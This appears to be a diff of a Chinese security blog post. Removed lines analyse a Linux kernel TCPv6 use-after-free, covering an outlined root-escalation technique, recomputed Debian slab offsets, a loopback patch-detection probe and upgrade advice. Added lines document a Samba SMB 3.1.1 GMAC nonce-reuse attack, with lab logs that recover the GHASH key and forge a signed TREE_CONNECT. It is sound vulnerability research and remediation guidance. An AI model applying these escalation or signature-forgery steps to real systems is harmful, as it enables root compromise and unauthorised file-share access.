-<p>这里把  <code>sk_prot</code> 、 <code>icsk_af_ops</code> 、 <code>socket-&gt;ops</code> 、 <code>sk_family</code>  都切换成了 IPv4 版本，却保留了  <code>pinet6</code>  和  <code>sk_destruct</code> 。再执行  <code>connect(AF_UNSPEC)</code>  清空状态并重新 bind/listen 作为 IPv4 listener 使用时，新连入的 child 由  <code>tcp_v4_syn_recv_sock()</code>  创建，可选回调参数传入  <code>NULL</code> （只有 IPv6 路径的  <code>ipv4_specific.syn_recv_sock</code>  会传入  <code>tcp_v6_mapped_child_init</code> ）。因此 child 从 <strong>TCP 缓存</strong>（2368 字节的  <code>tcp_sock</code> ）分配，但经由  <code>sock_copy()</code>  继承了 parent 的  <code>pinet6</code>  指针和  <code>tcp6_destruct_sock</code>  析构函数。</p>
-<p>当 parent 被释放后，那段  <code>ipv6_pinfo</code>  内存会归还给分配器。等 child 最终关闭时，调用路径进入  <code>sk_destruct()</code> 、 <code>tcp6_destruct_sock()</code> 、 <code>inet6_sock_destruct()</code>  直至  <code>inet6_cleanup_sock()</code> ：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">void</span> <span class="title">inet6_cleanup_sock</span><span class="params">(struct sock *sk)</span></span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">	<span class="class"><span class="keyword">struct</span> <span class="title">ipv6_pinfo</span> *<span class="title">np</span> = <span class="title">inet6_sk</span>(<span class="title">sk</span>);</span>   <span class="comment">/* 拿到的是已释放 parent 的尾巴 */</span></span><br><span class="line">	<span class="class"><span class="keyword">struct</span> <span class="title">sk_buff</span> *<span class="title">skb</span>;</span></span><br><span class="line">	...</span><br><span class="line">	skb = xchg(&amp;np-&gt;pktoptions, <span class="literal">NULL</span>);      <span class="comment">/* 8 字节写 0 */</span></span><br><span class="line">	kfree_skb(skb);</span><br><span class="line">	...</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>如果这 8 字节清零操作恰好落在存活的  <code>cred</code>  结构体上，被覆盖的正是  <code>fsuid</code>  和  <code>fsgid</code> （偏移 32 和 36），它们直接决定文件系统权限检查。在 Ubuntu 26.04 的参数下， <code>tcp6_sock</code>  大小 2560 字节、IPv6 尾部偏移 2432、 <code>pktoptions</code>  在尾部内偏移 +96（绝对偏移 2528）； <code>cred</code>  缓存步长为 192、 <code>fsuid</code>  位于 +32，因此方程  <code>((2560·i + 2528) mod 4096) = 192·j + 32</code>  在  <code>i = 0, 1, 8, 9</code>  四个槽位成立。PoC 创建 384 对 listener/child，用 160 对 AF_UNIX socket 各写入 32768/32767 字节促发页回收与整理，把 6800 个 victim（另加三倍诱饵）的  <code>cred</code>  布局到回收页内；关闭 child 后根据  <code>setfsuid(-1)</code>  返回值识别命中的 victim，随后写入  <code>/sys/kernel/uevent_helper</code>  并触发  <code>/sys/class/mem/null/uevent</code> ，借脚本将副本  <code>chown 0:0</code>  及  <code>chmod 04711</code>  后启动 root shell。</p>
-<h2 id="在-debian-13-上检查修复状态"><a class="anchor" href="#在-debian-13-上检查修复状态">#</a> 在 Debian 13 上检查修复状态</h2>
-<p>检查全部使用只读信息或本机回环自建 socket，不涉及任何提权操作：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ uname -r</span><br><span class="line">6.12.115+deb13.1-amd64</span><br><span class="line">$ apt-cache policy linux-image-amd64 | head -3</span><br><span class="line">  Installed: 6.12.115-2</span><br><span class="line">  Candidate: 6.12.122-1          <span class="comment"># trixie-security，已含 6.12.121 的修复</span></span><br><span class="line">$ pahole -C inet_connection_sock /sys/kernel/btf/vmlinux | grep -E <span class="string">&#x27;unhashed_state|icsk_pmtu_cookie|icsk_ca_ops&#x27;</span></span><br><span class="line">	__u32                      icsk_pmtu_cookie;     /*  1236     4 */</span><br><span class="line">	const struct tcp_congestion_ops  * icsk_ca_ops;  /*  1240     8 */</span><br><span class="line"><span class="comment"># 没有 unhashed_state 这个字段 —— 6.12.115 在 6.12.121 之前，没修</span></span><br></pre></td></tr></table></figure>
-<p>判断补丁是否合入最直接的方式就是查  <code>unhashed_state</code>  字段：一条  <code>pahole</code>  命令即可完成，不需要联网或修改系统状态。修复后的内核会新增这个 1 字节成员并推动  <code>icsk_ca_ops</code>  向后偏移；当前机器里  <code>icsk_ca_ops</code>  仍位于 1240，说明 6.12.115 尚未合入修复。</p>
-<p>另一种方法是用行为探测。两处修复都会改变相应 UAPI 的返回值，已修复返回  <code>EINVAL</code>  或  <code>ENOPROTOOPT</code> ，未修复返回 0。测试程序约 70 行：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">// uar_probe.c — 只看行为，不碰内存：判定内核是否含 CVE-2026-143204 / 143466 的修复</span></span><br><span class="line"><span class="comment">// 编译: gcc -O2 -Wall -o uar_probe uar_probe.c</span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&lt;arpa/inet.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&lt;errno.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&lt;netinet/in.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&lt;stdio.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&lt;string.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&lt;sys/socket.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&lt;unistd.h&gt;</span></span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">static</span> <span class="keyword">int</span> <span class="title">v4_listener</span><span class="params">(<span class="keyword">int</span> *port)</span> </span>&#123;</span><br><span class="line">    <span class="keyword">int</span> fd = socket(AF_INET, SOCK_STREAM, <span class="number">0</span>);</span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">sockaddr_in</span> <span class="title">a</span> = &#123;</span>.sin_family = AF_INET,</span><br><span class="line">                            .sin_addr.s_addr = htonl(INADDR_LOOPBACK)&#125;;</span><br><span class="line">    <span class="keyword">int</span> one = <span class="number">1</span>;</span><br><span class="line">    setsockopt(fd, SOL_SOCKET, SO_REUSEADDR, &amp;one, <span class="keyword">sizeof</span> one);</span><br><span class="line">    <span class="keyword">if</span> (bind(fd, (struct sockaddr *)&amp;a, <span class="keyword">sizeof</span> a) || listen(fd, <span class="number">8</span>)) <span class="keyword">return</span> <span class="number">-1</span>;</span><br><span class="line">    <span class="keyword">socklen_t</span> l = <span class="keyword">sizeof</span> a;</span><br><span class="line">    getsockname(fd, (struct sockaddr *)&amp;a, &amp;l);</span><br><span class="line">    *port = ntohs(a.sin_port);</span><br><span class="line">    <span class="keyword">return</span> fd;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">int</span> <span class="title">main</span><span class="params">(<span class="keyword">void</span>)</span> </span>&#123;</span><br><span class="line">    <span class="keyword">int</span> port;</span><br><span class="line">    <span class="keyword">int</span> srv = v4_listener(&amp;port);</span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">sockaddr_in</span> <span class="title">dst</span> = &#123;</span>.sin_family = AF_INET, .sin_port = htons(port),</span><br><span class="line">                              .sin_addr.s_addr = htonl(INADDR_LOOPBACK)&#125;;</span><br><span class="line"></span><br><span class="line">    <span class="comment">/* A: listen() -&gt; connect(AF_UNSPEC) -&gt; connect()   [CVE-2026-143204] */</span></span><br><span class="line">    <span class="keyword">int</span> a = v4_listener(&amp;(<span class="keyword">int</span>)&#123;<span class="number">0</span>&#125;);</span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">sockaddr</span> <span class="title">unspec</span> = &#123;</span>.sa_family = AF_UNSPEC&#125;;</span><br><span class="line">    <span class="keyword">int</span> ra = connect(a, &amp;unspec, <span class="keyword">sizeof</span> unspec);</span><br><span class="line">    errno = <span class="number">0</span>;</span><br><span class="line">    <span class="keyword">int</span> ca = connect(a, (struct sockaddr *)&amp;dst, <span class="keyword">sizeof</span> dst);</span><br><span class="line">    <span class="keyword">int</span> ea = errno;</span><br><span class="line">    <span class="built_in">printf</span>(<span class="string">&quot;A rc=%d connect_rc=%d errno=%d(%s) =&gt; %s\n&quot;</span>, ra, ca, ea, strerror(ea),</span><br><span class="line">           (ca != <span class="number">0</span> &amp;&amp; ea == EINVAL) ? <span class="string">&quot;PATCHED&quot;</span> : (ca == <span class="number">0</span> ? <span class="string">&quot;VULNERABLE&quot;</span> : <span class="string">&quot;OTHER&quot;</span>));</span><br><span class="line"></span><br><span class="line">    <span class="comment">/* B: listen() -&gt; shutdown(SHUT_RDWR) -&gt; connect()   [CVE-2026-143204] */</span></span><br><span class="line">    <span class="keyword">int</span> b = v4_listener(&amp;(<span class="keyword">int</span>)&#123;<span class="number">0</span>&#125;);</span><br><span class="line">    <span class="keyword">int</span> sb = shutdown(b, SHUT_RDWR);</span><br><span class="line">    errno = <span class="number">0</span>;</span><br><span class="line">    <span class="keyword">int</span> cb = connect(b, (struct sockaddr *)&amp;dst, <span class="keyword">sizeof</span> dst);</span><br><span class="line">    <span class="keyword">int</span> eb = errno;</span><br><span class="line">    <span class="built_in">printf</span>(<span class="string">&quot;B shutdown_rc=%d connect_rc=%d errno=%d(%s) =&gt; %s\n&quot;</span>, sb, cb, eb, strerror(eb),</span><br><span class="line">           (cb != <span class="number">0</span> &amp;&amp; eb == EINVAL) ? <span class="string">&quot;PATCHED&quot;</span> : (cb == <span class="number">0</span> ? <span class="string">&quot;VULNERABLE&quot;</span> : <span class="string">&quot;OTHER&quot;</span>));</span><br><span class="line"></span><br><span class="line">    <span class="comment">/* C/D: v4-mapped 子 socket 上的 IPV6_ADDRFORM   [CVE-2026-143466] */</span></span><br><span class="line">    <span class="keyword">int</span> l6 = socket(AF_INET6, SOCK_STREAM, <span class="number">0</span>);</span><br><span class="line">    <span class="keyword">int</span> zero = <span class="number">0</span>, one = <span class="number">1</span>;</span><br><span class="line">    setsockopt(l6, IPPROTO_IPV6, IPV6_V6ONLY, &amp;zero, <span class="keyword">sizeof</span> zero);</span><br><span class="line">    setsockopt(l6, SOL_SOCKET, SO_REUSEADDR, &amp;one, <span class="keyword">sizeof</span> one);</span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">sockaddr_in6</span> <span class="title">a6</span> = &#123;</span>.sin6_family = AF_INET6, .sin6_addr = IN6ADDR_ANY_INIT&#125;;</span><br><span class="line">    bind(l6, (struct sockaddr *)&amp;a6, <span class="keyword">sizeof</span> a6);</span><br><span class="line">    listen(l6, <span class="number">8</span>);</span><br><span class="line">    <span class="keyword">socklen_t</span> l6l = <span class="keyword">sizeof</span> a6;</span><br><span class="line">    getsockname(l6, (struct sockaddr *)&amp;a6, &amp;l6l);</span><br><span class="line">    <span class="keyword">int</span> cli = socket(AF_INET, SOCK_STREAM, <span class="number">0</span>);</span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">sockaddr_in</span> <span class="title">d6</span> = &#123;</span>.sin_family = AF_INET, .sin_port = a6.sin6_port,</span><br><span class="line">                             .sin_addr.s_addr = htonl(INADDR_LOOPBACK)&#125;;</span><br><span class="line">    connect(cli, (struct sockaddr *)&amp;d6, <span class="keyword">sizeof</span> d6);</span><br><span class="line">    <span class="keyword">int</span> child = accept(l6, <span class="literal">NULL</span>, <span class="literal">NULL</span>);</span><br><span class="line"></span><br><span class="line">    <span class="keyword">int</span> fam = AF_INET, fam0 = <span class="number">0</span>;</span><br><span class="line">    <span class="keyword">socklen_t</span> fl = <span class="keyword">sizeof</span> fam;</span><br><span class="line">    errno = <span class="number">0</span>;</span><br><span class="line">    <span class="keyword">int</span> g = getsockopt(child, IPPROTO_IPV6, IPV6_ADDRFORM, &amp;fam0, &amp;fl);</span><br><span class="line">    <span class="keyword">int</span> eg = errno;</span><br><span class="line">    errno = <span class="number">0</span>;</span><br><span class="line">    <span class="keyword">int</span> s = setsockopt(child, IPPROTO_IPV6, IPV6_ADDRFORM, &amp;fam, <span class="keyword">sizeof</span> fam);</span><br><span class="line">    <span class="keyword">int</span> es = errno;</span><br><span class="line">    <span class="built_in">printf</span>(<span class="string">&quot;D getsockopt_rc=%d errno=%d(%s) val=%d =&gt; %s\n&quot;</span>, g, eg, strerror(eg), fam0,</span><br><span class="line">           (g != <span class="number">0</span> &amp;&amp; eg == ENOPROTOOPT) ? <span class="string">&quot;PATCHED&quot;</span> : (g == <span class="number">0</span> ? <span class="string">&quot;VULNERABLE&quot;</span> : <span class="string">&quot;OTHER&quot;</span>));</span><br><span class="line">    <span class="built_in">printf</span>(<span class="string">&quot;C setsockopt_rc=%d errno=%d(%s) =&gt; %s\n&quot;</span>, s, es, strerror(es),</span><br><span class="line">           (s != <span class="number">0</span> &amp;&amp; es == ENOPROTOOPT) ? <span class="string">&quot;PATCHED&quot;</span> : (s == <span class="number">0</span> ? <span class="string">&quot;VULNERABLE&quot;</span> : <span class="string">&quot;OTHER&quot;</span>));</span><br><span class="line"></span><br><span class="line">    close(child); close(cli); close(l6); close(b); close(a); close(srv);</span><br><span class="line">    <span class="keyword">return</span> <span class="number">0</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>在 root 和  <code>setpriv --reuid=65534 --regid=65534 --clear-groups</code>  两种权限下运行输出完全一致，印证了触发过程不需要额外特权或 userns：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">A rc=0 connect_rc=0 errno=0(Success) =&gt; VULNERABLE</span><br><span class="line">B shutdown_rc=0 connect_rc=0 errno=0(Success) =&gt; VULNERABLE</span><br><span class="line">D getsockopt_rc=0 errno=0(Success) val=10 =&gt; VULNERABLE</span><br><span class="line">C setsockopt_rc=0 errno=0(Success) =&gt; VULNERABLE</span><br></pre></td></tr></table></figure>
-<p><code>val=10</code>  对应  <code>AF_INET6</code> ，符合旧实现中返回  <code>sk-&gt;sk_family</code>  的逻辑。在已修复的内核上，这四行输出应为  <code>EINVAL</code> （A/B，errno 22）和  <code>ENOPROTOOPT</code> （C/D，errno 95）。</p>
-<div class="note warning">
-<p>第一版探测程序把 D 放在 C 后面执行，结果得到  <code>D getsockopt_rc=-1 errno=95(ENOPROTOOPT)</code> ，险些误判为已修复。原因是  <code>setsockopt(IPV6_ADDRFORM)</code>  成功后  <code>socket-&gt;ops</code>  已切换为  <code>inet_stream_ops</code> ，后续  <code>getsockopt(IPPROTO_IPV6, …)</code>  不再进入  <code>do_ipv6_getsockopt()</code> ，而是落到 IPv4 默认分支返回  <code>ENOPROTOOPT</code> 。把 D 挪到 C 前面后才拿到真实的  <code>rc=0 val=10</code> 。编写内核行为探测代码时，调用顺序会直接影响判断结果。</p>
-</div>
-<p>另外也测了 classic BPF 过滤器的执行耗时。在  <code>6.12.115</code> 、2 vCPU 环境下使用  <code>BPF_PROG_TEST_RUN</code>  执行  <code>socket_filter</code> （N 条 ALU 指令加 exit，64 字节包），16 条指令平均 19 ns，1024 条平均 316 ns，4096 条（cBPF 的  <code>BPF_MAXINSNS</code>  上限）平均 1268 ns，单次执行分别为 210 ns 和 1713 ns。也就是说 classic BPF 在单包路径上最多只能拖出约 <strong>1.3 微秒</strong>的时间窗，竞态依赖的仍是双线程恰巧落在临界区几微秒的间隙内。</p>
-<h2 id="debian-13-的-tcpv6-slab-槽位复算"><a class="anchor" href="#debian-13-的-tcpv6-slab-槽位复算">#</a> Debian 13 的 TCPv6 slab 槽位复算</h2>
-<p>公开分析给出的 143466 落点方程基于 Ubuntu 26.04 内核参数。对比本机 BTF 与 slab 配置后可以看到，虽然  <code>tcp6_sock</code>  结构体总大小相同，但内部偏移和 slab 步长都不一致：</p>
-<table>
-<thead>
-<tr>
-<th>项</th>
-<th>本机 Debian 13・6.12.115</th>
-<th>公开目标 Ubuntu 26.04</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td><code>sizeof(struct tcp6_sock)</code></td>
-<td>2560 B</td>
-<td>2560 B</td>
-</tr>
-<tr>
-<td><code>inet6</code>  尾巴偏移</td>
-<td>2368</td>
-<td>2432</td>
-</tr>
-<tr>
-<td><code>ipv6_pinfo.pktoptions</code>  偏移</td>
-<td>+96 → 绝对 2464</td>
-<td>+96 → 绝对 2528</td>
-</tr>
-<tr>
-<td><code>ipv6_pinfo</code>  大小</td>
-<td>144 B</td>
-<td>—</td>
-</tr>
-<tr>
-<td><code>cred</code>  对象 /slab 步长</td>
-<td>184 B / 192 B</td>
-<td>— / 192 B</td>
-</tr>
-<tr>
-<td>TCPv6 slab</td>
-<td>order 3，12 obj，<strong>slab_size 2624</strong></td>
-<td>32 KiB，12 obj</td>
-</tr>
-<tr>
-<td>命中槽 i（j 为 cred 序号）</td>
-<td><strong>1, 3, 5, 10</strong>（j=5,11,17,0）</td>
-<td>0, 1, 8, 9</td>
-</tr>
-</tbody>
-</table>
-<p><code>/proc/slabinfo</code>  与  <code>/sys/kernel/slab/TCPv6/</code>  的数据一致： <code>object_size=2560</code> ，但因  <code>hwcache_align=1</code>  每个对象多占 64 字节，实际  <code>slab_size=2624</code> ，配置为  <code>order=3</code> 、 <code>objs_per_slab=12</code> 。计算对齐时必须使用<strong>步长 2624</strong> 而不是 2560：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">i:            0     1     2     3     4     5     6     7     8     9    10    11</span><br><span class="line">2624·i:       0  2624  5248  7872 10496 13120 15744 18368 20992 23616 26240 28864</span><br><span class="line">(+2464)%4096 2464   992  3616  2144   672  3296  1824   352  2976  1504    32  2656</span><br><span class="line">命中 cred:     —   j=5     —  j=11     —  j=17     —     —     —     —   j=0     —</span><br></pre></td></tr></table></figure>
-<p>步长变化后，命中槽位由  <code>&#123;0,1,8,9&#125;</code>  变为  <code>&#123;1,3,5,10&#125;</code> 。概率虽然还是 4/12，但<strong>槽位没有任何重合</strong>。其余未命中的 8 个槽位里，有 3 次落在  <code>cred+96</code> （ <code>session_keyring</code> ）、5 次落在  <code>cred+160</code> （ <code>group_info</code> ）。按 BTF 布局推断，命中这两处会导致  <code>xchg</code>  将指针清零，随后  <code>kfree_skb(原指针)</code>  触发 Oops 而无法提权。同一份利用代码在不同发行版上若不重新计算偏移，通常只会造成内核崩溃。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798061681018-15viy-blog_uar_143466.png?v=2" alt="Debian 13 6.12.115：tcp6_sock 尾巴偏移与 12 个 TCPv6 槽的落点复算" /></p>
-<p>相比之下，143204 依赖的堆参数在两个发行版上是一致的。Debian 13 本机的  <code>sizeof(struct sk_buff)=232</code> 、 <code>skbuff_fclone_cache</code>  对象 512、 <code>msg_msg</code>  头 48、 <code>pipe_buffer</code>  40 以及  <code>TCP</code>  缓存 2368 都与公开 PoC 中的 Ubuntu 参数相同，48+184=232 和 464 body 对应 512 对象的对齐关系在这里依然成立。</p>
-<div class="note danger">
-<p>由于  <code>IPV6_ADDRFORM</code>  被彻底移除，<strong>升级内核后仍调用它的旧程序会收到  <code>ENOPROTOOPT</code> </strong>，排查升级后兼容性报错时需要留意这一点。 <code>8cc3aef0cb19</code>  的提交说明也明确提示了 UAPI 行为变更；它附带的 pahole 输出里  <code>icsk_pmtu_cookie</code>  在 1208、 <code>unhashed_state</code>  在 1212，不同内核版本的结构体偏移存在差异，不要直接套用其他版本的偏移值。</p>
-</div>
-<h2 id="排查与升级建议"><a class="anchor" href="#排查与升级建议">#</a> 排查与升级建议</h2>
-<ol>
-<li><strong>确认内核是否包含修复</strong>：对照  <code>uname -r</code>  与稳定版修复线（6.1.194 / 6.6.164 / 6.12.121 / 6.18.67 / 7.3.8 及以上），或运行  <code>pahole -C inet_connection_sock /sys/kernel/btf/vmlinux | grep unhashed_state</code> ，输出该字段即代表已修复。缺少 BTF 的环境可以使用前文的四项行为探针。</li>
-<li><strong>升级内核并重启</strong>：Debian 13 的 trixie-security 已提供  <code>6.12.122-1</code> （DSA-6688-1），本机  <code>apt-cache policy</code>  显示 Candidate 为  <code>6.12.122-1</code> 、Installed 为  <code>6.12.115-2</code> ，说明尚待更新；bookworm 对应 DLA-4974-1 的  <code>6.1.194-1</code> 。截至 12 月 11 日，Ubuntu 16.04–26.04 与 RHEL 7–10 尚未发布修复包，建议关注厂商公告。</li>
-<li><strong>禁用 unprivileged userns 无法缓解</strong>：两个漏洞全程只依赖常规 socket 调用，不需要  <code>CAP_NET_ADMIN</code>  或 namespace。多租户主机、CI runner 和 K8s 节点应优先更新内核。</li>
-<li><strong>容器环境评估</strong>：触发过程只用到 socket、setsockopt 和 connect，不需要特权模式或额外挂载，这些调用均在默认 seccomp 白名单内，因此只要宿主机内核未修复就会受影响。</li>
-<li><strong>升级后关注兼容性日志</strong>：若出现  <code>ENOPROTOOPT</code>  或  <code>EINVAL</code> ，通常是旧程序撞上了被移除的 UAPI 行为。建议修改代码（用  <code>SO_DOMAIN</code>  替代  <code>getsockopt(IPV6_ADDRFORM)</code> ，或改用双栈 socket），不要回滚内核。</li>
-</ol>
-<p>这台 Debian 13 机器的  <code>6.12.115</code>  处于受影响范围，计划在维护窗口升级到  <code>6.12.122-1</code>  并重启。它仅作个人使用，未运行 Docker，也没有对外提供容器或 CI 服务。前面 4 项探针只操作本机回环上的临时 socket，结束后立即关闭，没有加载内核模块或执行任何写内核内存的操作。</p>
-<h2 id="参考"><a class="anchor" href="#参考">#</a> 参考</h2>
+<h2 id="gmac-的-nonce-为什么会重复"><a class="anchor" href="#gmac-的-nonce-为什么会重复">#</a> GMAC 的 nonce 为什么会重复</h2>
+<p>SMB 3.1.1 支持协商签名算法，NEGOTIATE 请求中携带 0x0008（SMB2_SIGNING_CAPABILITIES）上下文，双方从以下三种算法里选择：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">0x0000  HMAC-SHA256     （&lt;= 3.0.2 的默认）</span><br><span class="line">0x0001  AES-128-CMAC    （&gt;= 3.0.2 的默认）</span><br><span class="line">0x0002  AES-128-GMAC    （只有 3.1.1 有）</span><br></pre></td></tr></table></figure>
+<p>Samba 从 4.15.0 起支持 AES-128-GMAC，并在  <code>server smb3 signing algorithms</code>  和  <code>client smb3 signing algorithms</code>  的默认列表中将它排在首位。两台默认配置的 Samba 启用 SMB 3.1.1 通信时，最终协商出的就是 GMAC。</p>
+<p>GMAC 相当于只保留认证部分的 AES-GCM，把 Signature 字段清零后的整条 PDU 作为 AAD，计算 16 字节 tag。它的 12 字节 nonce 定义如下：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">nonce = LE64(MessageId) || LE32(flags &amp; 1)      // bit0: 服务器→客户端；bit1: SMB2 CANCEL</span><br></pre></td></tr></table></figure>
+<p>这是 MS-SMB2 规范里的固定格式。GCM/GMAC 要求同一把密钥下 nonce 绝不重复，一旦发生重复，将两个 tag 异或即可消去掩码并解出 GHASH 的乘法子密钥 H，后续便能伪造任意消息的签名。</p>
+<p>单个连接内 MessageId 单调递增，不会出现冲突。隐患出在作用域不匹配：签名密钥属于会话级别，MessageId 属于连接级别。</p>
+<h2 id="两种触发路径"><a class="anchor" href="#两种触发路径">#</a> 两种触发路径</h2>
+<h3 id="路径-amultichannel-会话绑定"><a class="anchor" href="#路径-amultichannel-会话绑定">#</a> 路径 A：multichannel 会话绑定</h3>
+<p>SMB Multichannel 允许同一个会话绑定到多条连接。按 MS-SMB2 3.3.5.2.4 的规定，新连接发来带 SMB2_SESSION_FLAG_BINDING（0x0002）的 SESSION_SETUP 时，服务器必须使用<strong>该会话的 Session.SigningKey</strong> 验签，请求和对应的 MPR 响应也由这把会话密钥签名。</p>
+<p>每建立一次新连接并绑定，MessageId 都从 1 重新开始，签名密钥却仍是原来的 K，两次 bind 就会在 mid=1 上复用同一个 nonce。会话 ID 和 ClientGuid 都出现在明文头里，中间人不需要持有任何密钥，只需新建连接发起 bind 就能诱导服务器用会话密钥签发响应。攻击者也可以主动中断客户端的辅助通道，促使客户端重连并重新 bind。</p>
+<h3 id="路径-bsession_setup-错误响应签名"><a class="anchor" href="#路径-bsession_setup-错误响应签名">#</a> 路径 B：SESSION_SETUP 错误响应签名</h3>
+<p>在 Samba 的调度逻辑里，SESSION_SETUP 属于特例：进行通用签名校验时请求尚未绑定到 session 对象，因此跳过了前置验签。攻击者可以随意打开一条新连接，发送一条 SessionId 设为受害会话、Signature 随便填 16 字节的 SESSION_SETUP。服务器查到对应 session 后，会用受害会话的签名密钥为错误响应签名，而且 MessageId 完全由攻击者控制。</p>
+<p>这条路径不依赖 multichannel。构造三种不同形状的请求，就能触发三种不同的错误状态码，从而在同一个 MessageId 下得到三条内容不同、tag 各异的响应：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">plain   status=0xc0000203   （普通 SESSION_SETUP，带一个 SPNEGO blob）</span><br><span class="line">bind    status=0xc00000d0   （带 BINDING flag）</span><br><span class="line">noblob  status=0xc000000d   （SecurityBufferOffset/Length 都不给）</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798231810200-gdqkv-gmac-fig1.png?v=2" alt="两条 nonce 重用路径与 GHASH 密钥恢复流程" /></p>
+<h2 id="samba-42313-实验记录"><a class="anchor" href="#samba-42313-实验记录">#</a> Samba 4.23.13 实验记录</h2>
+<p>服务端为自行编译的 Samba 4.23.13，配置  <code>server min protocol = SMB3_11</code> 、 <code>server multi channel support = yes</code> 、 <code>server smb3 signing algorithms = AES-128-GMAC AES-128-CMAC</code> 。客户端借助 impacket 的 NTLM 实现构造原始 SMB2 报文，并自行计算签名。</p>
+<h3 id="三次-bind-产生同-nonce-不同-tag"><a class="anchor" href="#三次-bind-产生同-nonce-不同-tag">#</a> 三次 bind 产生同 nonce 不同 tag</h3>
+<p>先在连接 A 上完成正常认证（ss1 → 0xc0000016，ss2 → 0x0）。随后使用相同的 ClientGuid 新建三条连接 B、C、D，首条请求均发送带 BINDING 标志、MessageId=1 的 SESSION_SETUP：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">[A] dialect=0x311 sign_algo=AES-128-GMAC cipher=None ctx=[(1, 38), (8, 4)]</span><br><span class="line">[A] ss1 status=0xc0000016 session_id=0x9af4e543</span><br><span class="line">[A] ss2 status=0x0 session_id=0x9af4e543</span><br><span class="line">[A] signing key = 65f4e508…03dff3</span><br><span class="line">[A] echo status=0x0 sig_ok=True</span><br><span class="line">[B] bind resp status=0xc0000016 mid=1 flags=0x9 sig_ok=True nonce=010000000000000001000000 tag=f1697daeb4f0252c8f5fc1fb560121b1</span><br><span class="line">[C] bind resp status=0xc0000016 mid=1 flags=0x9 sig_ok=True nonce=010000000000000001000000 tag=7ffdec63321e0d1cca22eacedcff33b4</span><br><span class="line">[D] bind resp status=0xc0000016 mid=1 flags=0x9 sig_ok=True nonce=010000000000000001000000 tag=5ad7d844f9b3755e3991cf17a945cf9b</span><br></pre></td></tr></table></figure>
+<p>12 字节 nonce  <code>010000000000000001000000</code>  对应 LE64 (1) 拼接 LE32 (1)，即 MessageId=1、flags bit0=1（响应方向）。由于三条响应携带的 NTLM challenge 各不相同，对应的 tag 也不一样。</p>
+<h3 id="恢复-ghash-子密钥-h"><a class="anchor" href="#恢复-ghash-子密钥-h">#</a> 恢复 GHASH 子密钥 H</h3>
+<p>将两条消息 z₁、z₂ 的 tag 异或后，未知项 E_K (J0) 被抵消，得到关于 H 的 GF (2¹²⁸) 多项式方程：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">t₁ ⊕ t₂ = GHASH_H(z₁) ⊕ GHASH_H(z₂)</span><br></pre></td></tr></table></figure>
+<p>求解该 13 次多项式，并用第三条 bind 响应做筛选：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">[gf2_128] polynomial degree 13 -&gt; 1 roots</span><br><span class="line">root candidates: 1</span><br><span class="line">after 3rd-pair filter: 1 candidate(s): [&#x27;a2ce4f439dcada54fa1dca159cc1c636&#x27;]</span><br><span class="line">recovered H = a2ce4f439dcada54fa1dca159cc1c636  matches true H: True</span><br></pre></td></tr></table></figure>
+<p>输出里的  <code>matches true H</code>  是实验中用会话密钥直接计算 AES_K (0) 得出的校验项（真实攻击者无法获得 K，这里仅用于核对计算结果）。多次重复测试时，候选根数量在 1~4 之间浮动，结合第三条 bind 响应验证后都能筛选出唯一结果。</p>
+<h3 id="计算-e_kj07-并伪造-tree_connect"><a class="anchor" href="#计算-e_kj07-并伪造-tree_connect">#</a> 计算 E_K (J0₇) 并伪造 TREE_CONNECT</h3>
+<p>恢复出 H 后，拦截通道 B 上一条合法的 mid=7 请求（TREE_CONNECT，明文和 tag 均可见）即可算出该 nonce 对应的掩码：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">E_K(J0_7) = t7 ⊕ GHASH_H(z7)</span><br></pre></td></tr></table></figure>
+<p>这样就可以在通道 C 上尚未使用过的 mid=7 位置构造任意伪造请求：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">E_K(J0_7) = bf7e7385823d331df30323e7bb90fa66</span><br><span class="line">forged TREE_CONNECT mid=7 tag=94011d909c3eedf812318efabff1cfbb</span><br><span class="line">[C] forged TREE_CONNECT status=0x0 tree_id=0xa8bd655</span><br></pre></td></tr></table></figure>
+<p>服务器校验签名通过，返回 STATUS_SUCCESS 并建立了树连接，整个过程没有使用会话密钥。</p>
